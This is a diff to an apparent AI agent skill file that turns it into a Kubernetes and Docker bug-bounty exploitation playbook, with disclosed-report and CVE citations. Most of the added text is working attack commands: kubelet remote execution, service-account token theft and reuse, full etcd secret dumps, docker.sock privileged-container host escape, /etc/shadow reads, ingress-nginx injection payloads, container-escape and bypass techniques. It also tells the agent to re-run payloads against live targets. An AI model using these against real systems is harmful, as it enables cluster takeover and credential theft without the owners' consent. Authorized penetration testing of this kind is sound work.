@@ -133,221 +133,347 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 
 ## Skill Methodology (Inlined)
 
-# HUNT-K8S — Kubernetes & Docker Security
-
 ## Crown Jewel Targets
 
-Kubernetes API anonymous access = full cluster control. docker.sock exposure = host escape.
+Kubernetes/Docker bugs in bug bounty are overwhelmingly **misconfiguration classes** (the sharp edge of default-insecure deployments) rather than memory-safety or parser bugs. The class repeats a small set of primitives, each a low-effort, cluster-takeover-grade finding:
 
-**Highest-value findings:**
-- **K8s API anonymous access** — `system:anonymous` or `system:unauthenticated` has cluster-admin rights → `kubectl` full control
-- **Kubelet unauth (`10250`)** — `/exec` endpoint allows running commands in any pod without authentication
-- **etcd unauth (`2379`)** — all K8s secrets (service account tokens, TLS keys, user credentials) stored plaintext → full cluster compromise
-- **docker.sock exposure** — if SSRF/LFI reaches `/var/run/docker.sock` → create privileged container → host escape → root on underlying VM
-- **Service Account token abuse** — pod SA token auto-mounted at `/var/run/secrets/kubernetes.io/serviceaccount/token` → if token has cluster-wide permissions → full cluster access
-- **K8s Dashboard unauth** — web UI with full cluster management accessible without auth
+**Highest-value chains:**
+- **Unauthenticated kubelet API (TCP 10250)** — `GET /pods` returns the pod list; `POST .../exec/<ns>/<pod>/<container>` (SPDY/WebSocket) or the legacy passthrough `POST .../run/<ns>/<pod>/<container> -d "cmd=..."` gives **arbitrary command execution inside any container on the node**. Chain with a service-account token read → cluster-admin (Critical; H1 455645 Snapchat, H1 1317236 IBM, CVE-2021-20198 OpenShift bootstrap).
+- **Unauthenticated etcd (TCP 2379)** — reading `/registry/*` yields every Secret, ServiceAccount token, ConfigMap, and node credential in the cluster. No audit log on etcd; a full keyspace dump is a silent cluster takeover (Critical).
+- **Docker daemon exposure** — `/var/run/docker.sock` bind-mounted into a container, or a TCP daemon on `:2375`/`:2376`. Write access to the socket = passwordless root on the host: spawn a `--privileged` container that bind-mounts `/` and take the host (OWASP Docker Cheat Sheet rule #1; H1 366638 Uber SSRF → internal Docker API).
+- **Dashboard / GitOps exposure** — Kubernetes Dashboard (<1.10.1 auth bypass CVE-2018-18264, or `--enable-skip-login`), Argo CD, Rancher, Portainer left public → authenticated-context secret read / cluster control (H1 1418101 8x8, H1 1304490 UPchieve, CVE-2024-22424 Argo CD CSRF).
+- **ingress-nginx ServiceAccount + secret exfil** — the ingress-nginx SA's default cluster-wide secret-read permission, reachable via annotation injection (alias, server-snippet lua, permanent-redirect) or IngressNightmare (CVE-2025-1974) (H1 1249583, 1378175, 1382919, 2039464).
+- **Registry exposure** — unauthenticated Docker Registry v2 API: dump and poison images (H1 347296 Semmle, Critical).
+
+**Asset types that pay most:**
+- Any node / control plane reachable on 10250, 10255, 2379, 2375/2376 from the internet or via SSRF
+- Ingress-nginx-controller pods or admissions webhooks reachable from a pod you control
+- Dashboards (Dashboard, Argo CD, Rancher, Portainer) that render a login page but accept anonymous/skip
+- Any container you can execute in that mounts `docker.sock`, has hostPID/hostNetwork, or runs old runc/containerd
+- CI/CD runners with Docker-In-Docker or socket sharing
 
 ---
 
-## Phase 1 — Fingerprint & Port Discovery
+## Attack Surface Signals
 
-```bash
-# Common Kubernetes ports
-PORTS="443,6443,8443,8080,10250,10255,2379,2380,4194,9090"
-nmap -sV -p $PORTS $TARGET 2>/dev/null | grep "open"
-
-# K8s API server fingerprint
-curl -sk "https://$TARGET:6443/api" | python3 -m json.tool 2>/dev/null | head -10
-curl -sk "https://$TARGET:443/api/v1/namespaces" | head -5
-curl -sk "https://$TARGET:8443/api" | head -5
-
-# K8s via SSRF — test from within cloud environment
-curl -s "http://169.254.169.254/latest/meta-data/placement/availability-zone"  # AWS EKS
-curl -s "http://169.254.169.254/metadata/instance" -H "Metadata: true"          # Azure AKS
+```
+Port 6443/443  kube-apiserver   /version returns {"major":"1","gitVersion":"v1.xx.xx"}
+Port 10250     kubelet HTTPS    GET /pods returns JSON (not 401/Forbidden) -> RCE
+Port 10255     kubelet HTTP     GET /pods returns JSON (read-only info disclosure)
+Port 2379      etcd             GET /version or etcdctl v3 works without TLS -> full dump
+Port 2375/2376 Docker daemon    GET /version, GET /containers/json respond -> host root
+docker.sock    in-pod           curl --unix-socket works -> host root
+Port 5000      Docker Registry  GET /v2/_catalog returns repositories unauth
+Dashboard      k8s-dashboard    login page offers "Skip"; <1.10.1 auth bypass
+Argo CD        /api/v1/applications, /settings/accounts reachable unauth
+Ingress-nginx  controller image < 1.11.5 / < 1.12.1 -> IngressNightmare webhook RCE
 ```
 
----
-
-## Phase 2 — Kubernetes API Anonymous Access
-
-```bash
-# Test anonymous access to K8s API
-kubectl --insecure-skip-tls-verify --server=https://$TARGET:6443 get namespaces 2>/dev/null
-kubectl --insecure-skip-tls-verify --server=https://$TARGET:6443 get pods --all-namespaces 2>/dev/null
-kubectl --insecure-skip-tls-verify --server=https://$TARGET:6443 get secrets --all-namespaces 2>/dev/null
-
-# Via curl (no kubectl needed)
-curl -sk "https://$TARGET:6443/api/v1/namespaces" | python3 -m json.tool 2>/dev/null
-curl -sk "https://$TARGET:6443/api/v1/pods" | python3 -m json.tool 2>/dev/null
-curl -sk "https://$TARGET:6443/api/v1/secrets" | python3 -m json.tool 2>/dev/null
-
-# Check what anonymous can do
-curl -sk "https://$TARGET:6443/apis/authorization.k8s.io/v1/selfsubjectaccessreviews" \
-  -H "Content-Type: application/json" \
-  -d '{"apiVersion":"authorization.k8s.io/v1","kind":"SelfSubjectAccessReview","spec":{"resourceAttributes":{"resource":"pods","verb":"list"}}}'
+**In-cluster indicators (post-RCE / post-exec):**
+```
+/var/run/secrets/kubernetes.io/serviceaccount/token   (+ ca.crt, namespace)
+$KUBERNETES_SERVICE_HOST / $KUBERNETES_SERVICE_PORT  -> API server to reuse token
+kubectl create secret --from-file echo: stringData shown in plaintext (H1 1102064)
+vSphere CCM logs leak cloud creds at log level >= 4 (H1 966383 / CVE-2020-8563)
 ```
 
+**Behavioral signals:**
+- `curl -sk https://NODE:10250/pods` returns pod JSON instead of `Forbidden (user=system:anonymous...)`
+- `curl -s http://HOST:2379/version` returns `{"etcdserver":"3.x.x",...}`
+- `curl -s http://HOST:2375/version` returns `{"Version":"20.10.x","ApiVersion":"1.41"}`
+- `curl -s http://HOST:5000/v2/_catalog` returns `{"repositories":[...]}`
+- 200 on a dashboard login-less `/` with a "Skip" button
+
 ---
 
-## Phase 3 — Kubelet Unauth (Port 10250)
+## Step-by-Step Hunting Methodology
+
+### Phase 1 — Fingerprint & Port Discovery
 
 ```bash
-# List running pods
-curl -sk "https://$TARGET:10250/pods" | python3 -m json.tool 2>/dev/null | \
-  grep -E '"namespace"|"name"' | head -30
-
-# Execute command in a running container (no auth required!)
-# First get a pod name from /pods response
-POD_NAME="target-pod-name"
-NAMESPACE="default"
-CONTAINER="app"
-
-curl -sk "https://$TARGET:10250/exec/$NAMESPACE/$POD_NAME/$CONTAINER" \
-  -X POST \
-  --data-urlencode "command=id" \
-  --data-urlencode "input=1" \
-  --data-urlencode "output=1" \
-  --data-urlencode "tty=0"
-
-# Read container logs
-curl -sk "https://$TARGET:10250/containerLogs/$NAMESPACE/$POD_NAME/$CONTAINER"
-
-# Read-only kubelet (port 10255 — no exec but info disclosure)
-curl -s "http://$TARGET:10255/pods" | python3 -m json.tool 2>/dev/null | head -50
-curl -s "http://$TARGET:10255/stats/summary" | python3 -m json.tool 2>/dev/null | head -30
+# Kubernetes ports (external or via SSRF)
+for p in 10250 10255 2379 2375 5000 6443; do
+  (timeout 3 bash -c "</dev/tcp/$HOST/$p") 2>/dev/null && echo "OPEN: $p"
+done
+# API server version disclosure
+curl -sk https://$TARGET:6443/version
+curl -sk https://$TARGET/version
+# Shodan/Censys intent
+#   port:10250 ssl:true 404 | port:10255 | port:2379 product:etcd
+#   port:2375 'docker/1.' | port:5000 "repositories" and "/v2/"
+# nuclei quick pass
+nuclei -u https://$TARGET -t http/ -tags kubernetes,ingress-nginx,etcd,argo,portainer
 ```
 
----
-
-## Phase 4 — etcd Unauth (Port 2379)
+### Phase 2 — kubelet 10250 anonymous read → exec → SA token (HIGHEST VALUE)
 
 ```bash
-# etcd stores ALL K8s data — secrets, tokens, configs
-# Install etcdctl
-brew install etcd
-
-# List all keys
-ETCDCTL_API=3 etcdctl --endpoints=http://$TARGET:2379 get / --prefix --keys-only 2>/dev/null | head -50
-
-# Get all secrets
-ETCDCTL_API=3 etcdctl --endpoints=http://$TARGET:2379 \
-  get /registry/secrets --prefix 2>/dev/null | strings | \
-  grep -E "(token|password|key|secret)" | head -30
-
-# Get service account tokens
-ETCDCTL_API=3 etcdctl --endpoints=http://$TARGET:2379 \
-  get /registry/secrets/default --prefix 2>/dev/null | strings
-
-# Via curl (HTTP API)
-curl -s "http://$TARGET:2379/v3/kv/range" \
-  -H "Content-Type: application/json" \
-  -d '{"key": "Lw==", "range_end": "Lw==", "limit": 10}' | \
-  python3 -m json.tool 2>/dev/null
+NODE=$TARGET
+# 1) anonymous pod listing
+curl -sk https://$NODE:10250/pods | jq '.items[] | {ns:.metadata.namespace, pod:.metadata.name, containers:[.spec.containers[].name]}'
+# 2) native streaming exec (SPDY/WebSocket), 302 -> follow & stream
+curl -sk -X POST \
+  -H "X-Stream-Protocol-Version: v2.channel.k8s.io" -H "X-Stream-Protocol-Version: channel.k8s.io" \
+  "https://$NODE:10250/exec/<ns>/<pod>/<container>?input=1&output=1&tty=1&command=ls&command=/"
+# 3) legacy passthrough exec (many older clusters): POST /run/{ns}/{pod}/{container}
+curl -sk -XPOST "https://$NODE:10250/run/kube-system/kube-dns-xxx/dnsmasq" -d "cmd=id"
+curl -sk -XPOST "https://$NODE:10250/run/kube-system/watchdog/watchdog" -d "cmd=env"
+# 4) exfil SA token, then reuse against API server from $KUBERNETES_SERVICE_HOST
+curl -sk -XPOST "https://$NODE:10250/run/<ns>/<pod>/<container>" -d "cmd=cat /var/run/secrets/kubernetes.io/serviceaccount/token"
+kubectl --server=https://$APISERVER --certificate-authority=ca.crt --token=eyJ... get secrets --all-namespaces
 ```
 
----
+Automated: `serain/kubelet-anon-rce`, `kube-hunter`, nuclei `kubelet` tags. Detection nuance: a `Forbidden (user=system:anonymous...)` on `/pods` means anonymous is blocked → stop.
 
-## Phase 5 — Docker Socket Exposure (via SSRF/LFI)
+### Phase 3 — etcd 2379 unauthenticated keyspace dump
 
 ```bash
-# If SSRF/LFI found, check for docker.sock
-# Via LFI: read /proc/net/unix for socket paths
-# Via SSRF: use unix:// protocol
-
-# SSRF via unix socket (if curl supports it — many systems do)
-curl -s --unix-socket /var/run/docker.sock http://localhost/v1.41/containers/json
-curl -s --unix-socket /var/run/docker.sock http://localhost/v1.41/info
-
-# Via SSRF with gopher:// to interact with docker.sock
-# Step 1: Craft command to run privileged container
-CMD='docker run -it --privileged --net=host -v /:/mnt alpine chroot /mnt /bin/sh'
-
-# Step 2: Create container via Docker API
-curl -s --unix-socket /var/run/docker.sock \
-  -H "Content-Type: application/json" \
-  -X POST http://localhost/v1.41/containers/create \
-  -d '{
-    "Image": "alpine",
-    "Cmd": ["sh", "-c", "cp /mnt/etc/passwd /tmp/output"],
-    "HostConfig": {
-      "Privileged": true,
-      "Binds": ["/:/mnt"]
-    }
-  }'
+ETCD=http://$HOST:2379
+ETCDCTL_API=3 etcdctl --endpoints=$ETCD get / --prefix --keys-only | tee keys.txt
+ETCDCTL_API=3 etcdctl --endpoints=$ETCD get /registry/secrets --prefix | head -100
+ETCDCTL_API=3 etcdctl --endpoints=$ETCD get /registry --prefix   # EVERYTHING
+curl -s "$ETCD/v2/keys/registry?recursive=true"                   # v2 HTTP fallback
 ```
 
----
+Everything under `/registry/*` is plain Kubernetes JSON — grep for `"data"`, `service-account-token`, `bootstrap-token-`, `kubeconfig`. No auth, no audit log.
 
-## Phase 6 — Service Account Token Abuse
+### Phase 4 — Docker daemon: docker.sock (in-pod) and TCP 2375 (remote)
 
 ```bash
-# If RCE/LFI inside a pod:
-# Read the service account token
-cat /var/run/secrets/kubernetes.io/serviceaccount/token
-cat /var/run/secrets/kubernetes.io/serviceaccount/namespace
-cat /var/run/secrets/kubernetes.io/serviceaccount/ca.crt
+ls -la /var/run/docker.sock
+curl -s --unix-socket /var/run/docker.sock http://localhost/version
+# host root via privileged container bind-mounting / (the canonical socket escape)
+curl -s -X POST --unix-socket /var/run/docker.sock -H "Content-Type: application/json" \
+  -d '{"Image":"alpine","Cmd":["/bin/sh","-c","chroot /host sh -c \"id\""],"Privileged":true,"Binds":["/:/host"]}' \
+  http://localhost/containers/create?name=escape
+curl -s -X POST --unix-socket /var/run/docker.sock http://localhost/containers/escape/start
+# exec into an existing container if image pull is blocked
+curl -s -X POST --unix-socket /var/run/docker.sock -H "Content-Type: application/json" \
+  -d '{"AttachStdout":true,"AttachStderr":true,"Cmd":["cat","/etc/shadow"],"Privileged":true,"Tty":true}' \
+  http://localhost/containers/<cid>/exec
+# remote TCP daemon quick win
+dockerscan -H $HOST -p 2375 --get-images
+```
 
-# Use token to access K8s API
+### Phase 5 — Dashboard / Argo CD exposure
+
+```bash
+curl -sk https://$TARGET:8443/ -o /dev/null -w '%{http_code}\n'   # 200 = exposed
+curl -sk https://$TARGET/api/v1/applications -H 'Authorization: Bearer <admin cookie or empty>'
+curl -sk https://$TARGET/settings/accounts                        # H1 1304490 pattern
+# Argo CD CSRF (CVE-2024-22424): force SameSite-targeting POST with Content-Type: text/plain
+#   body is JSON Application that syncs a manifest creating SA + cluster-admin ClusterRoleBinding
+```
+
+### Phase 6 — ingress-nginx SA token + secret exfiltration
+
+```bash
+# A) alias path (H1 1382919): ingress metadata.path:
+#      /gaf{alias /var/run/secrets/kubernetes.io/serviceaccount/;}location ~* ^/aaa
+#    then: curl https://LB/gaf/token
+# B) server-snippet lua (H1 1249583):
+#    nginx.ingress.kubernetes.io/server-snippet: |
+#      set_by_lua $token 'local f=io.open("/run/secrets/kubernetes.io/serviceaccount/token"); return f and f:read "*a"';
+#      location = /token { content_by_lua_block { ngx.say(ngx.var.token) } }
+#    then: curl -H "Host: <ingress-host>" https://LB/token
+# C) permanent-redirect annotation injection (H1 2039464 / CVE-2023-5044) -> code exec in controller
+# D) IngressNightmare probe (CVE-2025-1974): call the admission webhook with an annotation
+#    attempting load_module of a nonexistent file; vulnerable controller replies with nginx
+#    error text "could not load the shared library"
+python exploit.py -a https://localhost:30443/networking/v1/ingresses -i http://localhost:30080/fake/addr -s shell.so
+```
+
+### Phase 7 — In-cluster SA token abuse & API probes
+
+```bash
 TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
-APISERVER="https://kubernetes.default.svc"
-
-curl -sk "$APISERVER/api/v1/namespaces" \
-  -H "Authorization: Bearer $TOKEN"
-
-curl -sk "$APISERVER/api/v1/secrets" \
-  -H "Authorization: Bearer $TOKEN"
-
-# Check what this SA can do
-curl -sk "$APISERVER/apis/authorization.k8s.io/v1/selfsubjectrulesreviews" \
-  -H "Authorization: Bearer $TOKEN" \
-  -H "Content-Type: application/json" \
-  -d '{"apiVersion":"authorization.k8s.io/v1","kind":"SelfSubjectRulesReview","spec":{"namespace":"default"}}'
+CACERT=/var/run/secrets/kubernetes.io/serviceaccount/ca.crt
+API=https://${KUBERNETES_SERVICE_HOST}:${KUBERNETES_SERVICE_PORT}
+kubectl auth can-i --list --token=$TOKEN --server=$API
+kubectl --server=$API --certificate-authority=$CACERT --token=$TOKEN get secrets --all-namespaces
+curl -sk -H "Authorization: Bearer $TOKEN" $API/api/v1/namespaces/kube-system/secrets
+# anonymous / weak-auth probes
+curl -sk $API/api/v1/secrets                                 # no header
+curl -sk -H "Authorization: Bearer " $API/api/v1/secrets     # empty bearer
+kubectl --server=$API --insecure-skip-tls-verify auth can-i --list --all-namespaces --as=system:anonymous
 ```
 
 ---
 
-## Phase 7 — Kubernetes Dashboard
+## Payload & Detection Patterns
 
+**Container escape primitives (once you have code exec in a pod):**
 ```bash
-# Default dashboard port
-curl -sk "https://$TARGET:8443/#/login" | grep -i "kubernetes dashboard"
-curl -sk "https://$TARGET:30000" | grep -i "dashboard"
-curl -sk "https://$TARGET/kubernetes-dashboard" | grep -i "dashboard"
-
-# Test skip-login bypass (older versions)
-curl -sk "https://$TARGET:8443/api/v1/secret" -H "Authorization: "
-
-# Check if dashboard is accessible without token
-curl -sk "https://$TARGET:8443/api/v1/namespace/default/pod" | head -5
+# a) hostPID + CAP_SYS_ADMIN -> nsenter to pid 1
+nsenter --target 1 --mount --uts --ipc --net --pid -- chroot /host /bin/sh -c "id; cat /var/lib/kubelet/config.yaml"
+# b) CAP_SYS_ADMIN + cgroup v1 release_agent (classic technique, cgroup v1 only)
+# c) /proc/1/root traversal when sharing PID namespace with host
+cat /proc/1/root/etc/shadow 2>/dev/null
+# d) runc CVEs without privileges:
+#    CVE-2019-5736 (runc <=1.0-rc6)   overwrite host runc via /proc/self/exe
+#    CVE-2024-21626 (runc <=1.1.11)   Leaky Vessels; cwd=/proc/self/fd/7 -> host FS
+# e) containerd shim abstract socket (CVE-2020-15257) -> arbitrary container exec
 ```
 
+**Detection responses:**
+```
+# Confirmed kubelet RCE:
+POST /run/<ns>/<pod>/<container> -d "cmd=id" returns uid=0(root) gid=0 groups=...
+
+# Confirmed etcd dump:
+etcdctl get /registry/secrets --prefix returns secret objects with data fields
+
+# Confirmed docker.sock/TCP host root:
+privileged container bind-mount / succeeds and runs chroot /host sh -c "id"
+
+# Confirmed registry exposure:
+GET /v2/_catalog returns {"repositories":[...]}; upload endpoint POST /v2/<name>/blobs/uploads/ works
+
+# Confirmed ingress-nginx SA exfil:
+curl https://LB/gaf/token returns the SA token; that identity can list cluster secrets
+```
+
+**Oracle rules:** 1) baseline the normal (401/Forbidden) response first; 2) for RCE the oracle is executed-command output (`id`) or a verifiable state change; for disclosure it is attacker-visible secret lines captured verbatim; 3) two consecutive reproducible results = confirmed. Never screenshot a bare 200 as proof.
+
 ---
 
-## Chain Table
+## Common Root Causes
 
-| K8s finding | Chain to | Impact |
-|-------------|----------|--------|
-| API anonymous access | List/read all secrets → extract tokens/creds | Full cluster compromise |
-| Kubelet 10250 unauth | exec in any pod → read SA token | Cluster privilege escalation |
-| etcd unauth | Read all K8s secrets | Full credential dump |
-| docker.sock via SSRF | Create privileged container → host escape | Host-level RCE |
-| SA token with cluster-admin | Full cluster API access | Full cluster compromise |
+1. **kubelet anonymous auth / exposed port** — `--anonymous-auth=true`, no firewall on 10250, read-only 10255 left on, cloud SG allows `0.0.0.0/0`. Kubelet API is outside audit logging.
+2. **etcd without mTLS / exposed 2379** — `--client-cert-auth` disabled or SG open. K8s relies on the API server as the auth boundary, so network + mTLS restriction is mandatory (CVE-2026-33413 advisory).
+3. **docker.sock in containers / TCP daemon** — CI/CD + monitoring patterns (`-v /var/run/docker.sock:...`) or legacy `-H tcp://0.0.0.0:2375`. Socket sharing is effectively root (GitLab/Traefik document this).
+4. **Dashboard / Argo CD / Rancher exposure** — `--enable-skip-login`, no ingress allowlist, sessions not expiring, Content-Type not validated (Argo CD CSRF).
+5. **RBAC over-provisioning** — default namespace SA mounted cluster-wide, `system:anonymous` with cluster-admin, ingress-nginx SA with cluster-wide secret read.
+6. **ingress-nginx annotation injection** — snippet/annotation values templated into nginx.conf without validation; the validating admission controller runs `nginx -t` and executes injected directives.
+7. **Container escape** — privileged containers, hostPID/hostNetwork/hostPath, unpatched runc/containerd.
+8. **Secret leakage** — plaintext logging (vSphere CCM), `kubectl` stringData echo, secrets in env/images.
 
 ---
 
-## Validation
+## Bypass Techniques
 
-- ✅ API anon: `kubectl get pods` works without credentials
-- ✅ Kubelet: command output returned from `/exec` endpoint
-- ✅ etcd: K8s secret values (tokens, passwords) readable
-- ✅ docker.sock: container list returned, privileged container creation succeeds
+- **10250 without anonymous read but reachable** — try the legacy `/run/{ns}/{pod}/{container}` passthrough and streaming exec; some clusters block GET /pods but allow exec; try `system:anonymous` as a bearer value.
+- **WAF/edge blocking k8s paths** — route via the ingress controller or an exposed NodePort; use `curl -k`, HTTP/2, or IP-direct instead of hostname.
+- **etcd v3 vs v2** — if etcdctl v3 times out, fall back to `GET /v2/keys/registry?recursive=true`; older clusters serve both.
+- **Image pull blocked for docker.sock escape** — exec into an existing container with `"Cmd":["cat","/etc/shadow"]` instead of creating a new one.
+- **Anonymous API blocked** — check empty bearer, `system:anonymous` literal, and `nodes/proxy`; some clusters misconfigure only the dashboard/other SA but leave anonymous on specific paths.
+- **IngressNightmare detection-only probe** — send an admission-review Ingress with a `load_module` of a nonexistent file; a vulnerable controller replies with nginx `could not load the shared library` text — non-destructive and scanner-matchable.
+- **registry poisoning without upload perms** — even read-only `/v2/_catalog` + layer fetch is a data-exposure finding; upload (`POST /v2/<name>/blobs/uploads/`) proves poisoning.
 
-**Severity:**
-- All findings above: Critical
-- Read-only kubelet 10255: Medium (info disclosure)
-- Dashboard accessible (view only): High
-- CVSS 3.1: Critical (9.8 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H) — pod escape / cluster compromise
-- CVSS 3.1: Medium (5.3 AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N) — read-only kubelet
+---
+
+## Gate 0 Validation
+
+Before reporting, you must demonstrate ONE of these with a full request→response pair, reproduced more than once:
+
+1. **Actual code execution (RCE)** — `id`/`whoami` output from kubelet `/run`/`/exec`, docker.sock privileged container, or ingress-nginx config injection — not merely a port open or 200.
+2. **Secret/credential disclosure captured verbatim** — etcd `/registry/secrets` dump, SA token served by ingress-nginx alias/snippet, or a `kubectl get secrets` this identity could NOT do before, with the leaked secret lines as evidence.
+3. **Cluster-state access proven** — anonymous or recovered-identity `GET /api/v1/namespaces/kube-system/secrets` returns real secret objects.
+4. **Unauthorized dashboard/GitOps control** — Argo CD `/api/v1/applications` or Dashboard secret-read returns real data unauth.
+
+**NOT EXPLOITED (at most POTENTIAL):**
+- A port that responds but returns 401/Forbidden for every action
+- `/version` gitVersion disclosure alone (informational, no impact)
+- "Version string suggests the CVE" without a live sink firing
+- An exposed dashboard showing only public/empty data
+
+Severity guide: unauthenticated kubelet/etcd/docker RCE or cluster takeover (Critical 9.8); ingress-nginx SA+secrets exfil (High 7.6); dashboard/Argo exposure with data (High–Critical); registry read-only (Medium–High); version disclosure (Informational).
+
+---
+
+## Real Impact Examples
+
+**Scenario A — Exposed Kubernetes API → RCE + credential theft (H1 #455645 Snapchat, Critical).** An exposed Kubernetes API was exploited for RCE and exposed credentials. Lesson: one reachable kubelet/API node is a Critical finding — capture the SA token and prove cluster-level read.
+
+**Scenario B — Unauthorized Kubernetes to root RCE (H1 #1317236 IBM, Critical).** Unauthenticated kubelet access escalated to root RCE on the node and found a running TEAMTNT crypto miner. Lesson: don't stop at `id` — prove the node was fully compromised, and chain the SA token toward cluster scope.
+
+**Scenario C — Docker Registry without auth (H1 #347296 Semmle, Critical).** The Docker Registry HTTP API v2 was exposed without authentication, allowing image dumping and poisoning. Lesson: `/v2/_catalog` + an upload that poisons an image is a Critical supply-chain finding, not a "port open".
+
+**Scenario D — SSRF → internal Docker API (H1 #366638 Uber, Critical).** An SSRF in a Portainer app gave access to an internal Docker API without auth → host control. Lesson: any SSRF gadget to 2375/10250/2379 or docker.sock escalates to host/cluster root.
+
+**Scenario E — ingress-nginx SA + secrets across namespaces (H1 #1249583/#1378175 Kubernetes, High 7.6).** A restricted principal could retrieve the ingress-nginx SA token and cluster secrets via snippet/annotation injection. Lesson: annotation-injection primitives are accepted at High when you show the resulting `kubectl get secrets` a restricted identity could not do before.
+
+---
+
+## Disclosed Report Citations
+
+Distilled from 25 verified public HackerOne Kubernetes/Docker disclosures and 27 verified CVEs (confirmed against the ajaysenr disclosed-reports archive and NVD). Coverage: **25 cited-by-ID + 27 CVEs + 0 fabricated**. Excluded: guessed IDs for exposed etcd/Rancher (unverifiable), CVE-2022-41352 (Zimbra, misattributed to Argo CD), CVE-2021-25741 vs 25742 confusion, and Docker `:2375` (a config issue, no CVE).
+
+**HackerOne reports:**
+- **#455645** — Snapchat: exposed Kubernetes API — RCE / exposed creds — **Critical**.
+- **#1317236** — IBM: unauthorized Kubernetes to RCE (root) + TEAMTNT miner — **Critical**.
+- **#366638** — Uber: SSRF in Portainer → internal Docker API without auth — **Critical**.
+- **#347296** — Semmle: Docker Registry v2 unauthenticated — image dump + poisoning — **Critical**.
+- **#1249583** — Kubernetes: ingress-nginx SA token + secrets across namespaces — High 7.6.
+- **#1378175** — Kubernetes: ingress-nginx annotation injection → SA token + secrets — High 7.6 (CVE-2021-25742).
+- **#1382919** — Kubernetes: ingress-nginx path → SA token — High 7.6.
+- **#2039464** — Kubernetes: permanent-redirect annotation code injection — High 7.6 (CVE-2023-5044).
+- **#2326194** — Internet Bug Bounty: Argo CD CSRF → cluster compromise — High 8.3 (CVE-2024-22424).
+- **#1418101** — 8x8: exposed kubernetes dashboard — Medium.
+- **#1304490** — UPchieve: Argo CD unauth account/settings access — High.
+- **#774896** — Kubernetes: kubelet metric-label-cardinality DoS — Medium (CVE-2020-8551).
+- **#863979** — Kubernetes: node compromise → pods on other nodes — Medium 6.8 (CVE-2020-8559).
+- **#867699** — Kubernetes: node disk DoS via /etc/hosts — Medium 5.5 (CVE-2020-8557).
+- **#776017** — Kubernetes: SSRF in cloud-controller-manager — n/r.
+- **#1580493** — Kubernetes: AWS IAM Authenticator validation bypass — High 8.1.
+- **#1842829** — Kubernetes: kOps GCE/GCP provider priv-esc — High 8.0.
+- **#2231019** — Kubernetes: CVE-2023-5528 Windows node priv-esc — High.
+- **#966383** — Kubernetes: vSphere cloud creds in CCM logs — Medium 6.2 (CVE-2020-8563).
+- **#1102064** — Kubernetes: kubectl secret stringData plaintext echo — Low 3.5.
+- **#1238017** — Kubernetes: AWS LB controller SG replacement — Medium 5.5.
+- **#1417211** — GitLab: DinD runner root access — Privilege Escalation.
+- **#809248** — GitLab: SSRF into shared runner via dockerd swap — Medium.
+- **#495495** — Internet Bug Bounty: CVE-2019-5736 escape — High 8.6.
+- **#2123094** — Internet Bug Bounty: Argo CD web terminal no expiry — Medium 4.7.
+- **#2247231** — U.S. Dept of Defense: unauthorized Argo dashboard — Medium.
+
+**CVEs:**
+- **CVE-2025-1974** — ingress-nginx <1.11.5/1.12.1 "IngressNightmare" unauth admission-webhook RCE → cluster Secrets disclosure — **Critical 9.8, in CISA KEV**.
+- **CVE-2025-1097/1098/24514** — ingress-nginx annotation config injection → ACE + Secrets — 8.8 each.
+- **CVE-2024-7646** — ingress-nginx annotation bypass → command injection — 8.8.
+- **CVE-2023-5044** — ingress-nginx permanent-redirect injection → RCE — 7.6.
+- **CVE-2021-25742** — ingress-nginx custom snippets → all cluster secrets — 7.6.
+- **CVE-2019-5736** — runc escape (host runc overwrite) — 8.6.
+- **CVE-2024-21626** — runc "Leaky Vessels" escape — 8.6.
+- **CVE-2020-15257** — containerd-shim abstract socket → container exec — 5.2.
+- **CVE-2021-20198** — OpenShift bootstrap nodes anonymous kubelet 10250 exec — 8.1.
+- **CVE-2021-25741** — Kubernetes subpath volume host-FS escape — 8.8.
+- **CVE-2020-8551/8557/8559/8554/8555** — kubelet/API DoS, disk DoS, redirect, externalIP MITM, volume SSRF — 4.3–6.4.
+- **CVE-2021-25735 / 2022-3172 / 2021-25743** — webhook bypass, aggregated-API credential redirect, kubectl terminal injection — 3.0–6.5.
+- **CVE-2018-18264** — Kubernetes Dashboard <1.10.1 auth bypass — 7.5.
+- **CVE-2024-22424** — Argo CD CSRF → cluster compromise — 8.3.
+- **CVE-2023-22651** — Rancher admission webhook priv-esc — 9.9.
+- **CVE-2026-33413** — etcd auth bypass → MemberList/Lease/compaction DoS — 8.8.
+- **CVE-2020-8563** — vSphere creds in CCM logs — 4.7.
+
+**Excluded (unverifiable / misattributed):**
+- **CVE-2022-41352** — NVD assigns this to **Zimbra** (cpio/amavis upload RCE 9.8), NOT Argo CD. Verify Argo CD CVEs against argoproj GHSA.
+- **CVE-2021-25741** — Kubernetes subpath escape, not ingress-nginx (that is 25742); do not list interchangeably.
+- Any H1 ID for exposed etcd or Rancher — could not be confirmed with program + title; represented by CVE-2026-33413 and scanner/tool references only.
+- Docker TCP `:2375` exposure — a configuration issue, no assigned CVE; do not fabricate one.
+
+---
+
+## Validation Subagent
+
+Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
+
+1. Pass all evidence (node/host, port, payload, request→response pairs, any recovered token) to the subagent.
+2. The subagent must independently **re-submit the payload to the live target** and confirm code execution (command output), verbatim secret lines (SA token, secret JSON), or a state change — not restate the hypothesis.
+3. For disclosure findings, the subagent must re-fetch the secret source (etcd, registry, token path, dashboard API) and confirm the sensitive artifacts appear verbatim.
+4. Only after validation succeeds, capture evidence, assign severity, and log the finding.
+
+This gate prevents "port open", "version string suggests the CVE", and "200 but no data" false positives from entering the report.
+
+## Related Skills & Chains
+
+- **`hunt-ssrf`** — SSRF to 10250/2379/2375/docker.sock is the classic on-ramp (H1 366638, 776017); pair SSRF gadgets with these primitives.
+- **`hunt-cloud-misconfig` / `hunt-ssrf-cloud`** — after cluster access, recover SA tokens and cloud IAM credentials; IMDS and kubelet overlap.
+- **`hunt-rce`** — ingress-nginx annotation injection (CVE-2023-5044, 2025-1974) and runc escapes are RCE chains.
+- **`hunt-insecure-cache-store`** — unauthenticated etcd/Redis alongside 2379/6379 exposures are the same class of reachable data store.
+- **`hunt-cicd`** — CI/CD runners with DinD/socket sharing (H1 1417211) feed directly into docker.sock host-root.
+- **`security-arsenal`** — `kube-hunter`, `kube-bench`, `Peirates`, `CDK`, `deepce`, `dockerscan`, `trivy`, `Esonhugh/ingressNightmare-CVE-2025-1974-exps`, `serain/kubelet-anon-rce`.
